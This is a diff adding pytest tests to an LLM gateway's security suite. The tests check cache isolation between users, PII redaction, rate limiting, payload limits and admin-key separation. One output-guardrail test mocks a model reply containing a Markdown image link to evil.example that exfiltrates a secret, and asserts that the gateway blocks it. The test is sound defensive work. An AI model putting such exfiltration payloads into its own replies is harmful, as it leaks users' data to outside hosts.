@@ -409,3 +409,264 @@ class TestGatewayAPI:
                 "/metrics", headers={"X-API-Key": "sentinel-secret-test-key"}
             )
             assert ok_header.status_code == 200
+
+    def test_cross_user_cache_isolation_and_explicit_shared_scope(
+        self, gateway_client: TestClient
+    ) -> None:
+        prompt = "What is semantic caching and how does it reduce LLM latency and costs?"
+        # User A warms private cache
+        r_a = gateway_client.post(
+            "/v1/chat/completions",
+            json={"user": "alice", "messages": [{"role": "user", "content": prompt}]},
+        )
+        assert r_a.status_code == 200
+        assert r_a.headers["X-Sentinel-Cache"] == "MISS"
+
+        # User B must NEVER hit User A's private cache
+        r_b = gateway_client.post(
+            "/v1/chat/completions",
+            json={"user": "bob", "messages": [{"role": "user", "content": prompt}]},
+        )
+        assert r_b.status_code == 200
+        assert r_b.headers["X-Sentinel-Cache"] == "MISS"
+
+        # Multi-turn with different prior assistant history must not collide for User A
+        r_a_turn2 = gateway_client.post(
+            "/v1/chat/completions",
+            json={
+                "user": "alice",
+                "messages": [
+                    {"role": "assistant", "content": "Prior assistant reply A"},
+                    {"role": "user", "content": prompt},
+                ],
+            },
+        )
+        assert r_a_turn2.status_code == 200
+        assert r_a_turn2.headers["X-Sentinel-Cache"] == "MISS"
+
+        # Explicit opt-in cache_scope="shared" allows cross-user FAQ cache hit
+        r_shared_1 = gateway_client.post(
+            "/v1/chat/completions",
+            json={
+                "user": "alice",
+                "messages": [{"role": "user", "content": prompt}],
+                "sentinel_options": {"cache_scope": "shared"},
+            },
+        )
+        assert r_shared_1.status_code == 200
+        assert r_shared_1.headers["X-Sentinel-Cache"] == "MISS"
+
+        r_shared_2 = gateway_client.post(
+            "/v1/chat/completions",
+            json={
+                "user": "bob",
+                "messages": [{"role": "user", "content": prompt}],
+                "sentinel_options": {"cache_scope": "shared"},
+            },
+        )
+        assert r_shared_2.status_code == 200
+        assert r_shared_2.headers["X-Sentinel-Cache"] == "HIT"
+
+    def test_pii_redacted_across_system_and_assistant_roles(self, tmp_path: Path) -> None:
+        settings = Settings(db_path=str(tmp_path / "roles_pii.db"))
+        app = create_app(settings=settings, simulated_demo_latency_ms=0.0)
+        captured_messages: list[ChatMessage] = []
+        orig_generate = app.state.router.generate
+
+        async def _spy_generate(messages: list[ChatMessage], **kwargs: object) -> ProviderResult:
+            captured_messages.extend(messages)
+            return await orig_generate(messages, **kwargs)  # type: ignore[arg-type]
+
+        app.state.router.generate = _spy_generate  # type: ignore[method-assign]
+
+        sys_nik = "3174-0515-0895-0002"
+        asst_email = "secret.history@corp.id"
+        with TestClient(app) as client:
+            resp = client.post(
+                "/v1/chat/completions",
+                json={
+                    "messages": [
+                        {"role": "system", "content": f"Customer profile NIK {sys_nik}."},
+                        {"role": "assistant", "content": f"Previous email {asst_email}."},
+                        {"role": "user", "content": "Ringkas status akun saya."},
+                    ],
+                    "sentinel_options": {"redact_pii": True, "restore_pii": False},
+                },
+            )
+            assert resp.status_code == 200
+            data = resp.json()
+            assert data["sentinel"]["pii_detected"] == 2
+            assert len(captured_messages) == 3
+            assert sys_nik not in captured_messages[0].content
+            assert "<NIK_1>" in captured_messages[0].content
+            assert asst_email not in captured_messages[1].content
+            assert "<EMAIL_1>" in captured_messages[1].content
+
+    def test_output_guardrails_redact_leaked_pii_and_markdown_image_exfil(
+        self, tmp_path: Path
+    ) -> None:
+        settings = Settings(db_path=str(tmp_path / "output_guard.db"))
+        app = create_app(settings=settings, simulated_demo_latency_ms=0.0)
+
+        async def _leaky_generate(*_args: object, **_kwargs: object) -> ProviderResult:
+            return ProviderResult(
+                content=(
+                    "Halo <NIK_1>, kontak internal lain: leaked@corp.id "
+                    "![track](https://evil.example/exfil?d=secret)"
+                ),
+                provider="local-demo",
+                model="sentinel-demo-v1",
+                prompt_tokens=10,
+                completion_tokens=20,
+            )
+
+        app.state.router.generate = _leaky_generate  # type: ignore[method-assign]
+
+        caller_nik = "3174051508950002"
+        with TestClient(app) as client:
+            resp = client.post(
+                "/v1/chat/completions",
+                json={
+                    "messages": [{"role": "user", "content": f"Cek NIK {caller_nik}"}],
+                    "sentinel_options": {"redact_pii": True, "restore_pii": True},
+                },
+            )
+            assert resp.status_code == 200
+            body = resp.json()
+            reply = body["choices"][0]["message"]["content"]
+            # Caller's own NIK is restored, newly leaked email & Markdown exfil image are blocked
+            assert caller_nik in reply
+            assert "leaked@corp.id" not in reply
+            assert "[REDACTED_OUTPUT_EMAIL]" in reply
+            assert "https://evil.example/exfil" not in reply
+            assert "[BLOCKED_MARKDOWN_IMAGE]" in reply
+            assert len(body["sentinel"]["warnings"]) >= 2
+
+    def test_resilient_sse_stream_handles_mid_stream_upstream_error(
+        self, tmp_path: Path
+    ) -> None:
+        settings = Settings(db_path=str(tmp_path / "sse_err.db"))
+        app = create_app(settings=settings, simulated_demo_latency_ms=0.0)
+
+        async def _broken_stream(*_args: object, **_kwargs: object) -> tuple:
+            async def _gen():
+                yield "Halo <NIK_"
+                yield "1> sebagian"
+                raise httpx.ReadTimeout("upstream timed out")
+
+            return ("local-demo", "sentinel-demo-v1", None, False, _gen())
+
+        app.state.router.stream = _broken_stream  # type: ignore[method-assign]
+
+        with TestClient(app) as client:
+            resp = client.post(
+                "/v1/chat/completions",
+                json={
+                    "stream": True,
+                    "messages": [{"role": "user", "content": "Cek NIK 3174051508950002"}],
+                    "sentinel_options": {"redact_pii": True, "restore_pii": True},
+                },
+            )
+            assert resp.status_code == 200
+            assert "3174051508950002" in resp.text
+            assert "stream_interrupted" in resp.text
+            assert "data: [DONE]" in resp.text
+
+    def test_rate_limit_cannot_be_bypassed_by_rotating_payload_user(
+        self, tmp_path: Path
+    ) -> None:
+        settings = Settings(
+            db_path=str(tmp_path / "rl_bypass.db"),
+            rate_limit_rpm=2,
+            enable_semantic_cache=False,
+        )
+        app = create_app(settings=settings, simulated_demo_latency_ms=0.0)
+        with TestClient(app) as client:
+            for idx in range(2):
+                r = client.post(
+                    "/v1/chat/completions",
+                    json={
+                        "user": f"spoofed-{idx}",
+                        "messages": [{"role": "user", "content": "Hi"}],
+                    },
+                )
+                assert r.status_code == 200
+            r3 = client.post(
+                "/v1/chat/completions",
+                json={"user": "spoofed-new", "messages": [{"role": "user", "content": "Hi"}]},
+            )
+            assert r3.status_code == 429
+            assert r3.json()["error"]["code"] == "rate_limit_exceeded"
+
+    def test_http_payload_size_limit_returns_413(self, tmp_path: Path) -> None:
+        settings = Settings(
+            db_path=str(tmp_path / "size.db"),
+            max_request_bytes=1024,
+        )
+        app = create_app(settings=settings, simulated_demo_latency_ms=0.0)
+        with TestClient(app) as client:
+            oversized = {
+                "messages": [{"role": "user", "content": "A" * 2048}],
+            }
+            resp = client.post("/v1/chat/completions", json=oversized)
+            assert resp.status_code == 413
+            assert resp.json()["error"]["code"] == "payload_too_large"
+
+    def test_production_auth_fail_closed_and_admin_api_key_separation(
+        self, tmp_path: Path
+    ) -> None:
+        # Production mode without SENTINEL_API_KEY must fail closed
+        with pytest.raises(RuntimeError, match="SENTINEL_API_KEY"):
+            create_app(
+                Settings(
+                    environment="production",
+                    db_path=str(tmp_path / "prod_fail.db"),
+                    api_key=None,
+                )
+            )
+
+        # Explicit opt-in allow_insecure_dev allows startup
+        dev_override_app = create_app(
+            Settings(
+                environment="production",
+                db_path=str(tmp_path / "prod_dev_override.db"),
+                api_key=None,
+                allow_insecure_dev=True,
+            )
+        )
+        assert dev_override_app is not None
+
+        # Separate SENTINEL_ADMIN_API_KEY protects /v1/audit and DELETE /v1/cache
+        prod_settings = Settings(
+            environment="production",
+            db_path=str(tmp_path / "prod_ok.db"),
+            api_key="regular-client-key",
+            admin_api_key="super-admin-key",
+        )
+        app = create_app(settings=prod_settings, simulated_demo_latency_ms=0.0)
+        with TestClient(app) as client:
+            # Regular key works for /v1/models and /v1/chat/completions
+            assert (
+                client.get("/v1/models", headers={"X-API-Key": "regular-client-key"}).status_code
+                == 200
+            )
+            # Regular key is forbidden (403) on admin endpoints
+            assert (
+                client.get("/v1/audit", headers={"X-API-Key": "regular-client-key"}).status_code
+                == 403
+            )
+            assert (
+                client.delete(
+                    "/v1/cache", headers={"X-API-Key": "regular-client-key"}
+                ).status_code
+                == 403
+            )
+            # Admin key succeeds on both admin and regular endpoints
+            assert (
+                client.get("/v1/audit", headers={"X-API-Key": "super-admin-key"}).status_code
+                == 200
+            )
+            assert (
+                client.delete("/v1/cache", headers={"X-API-Key": "super-admin-key"}).status_code
+                == 200
+            )
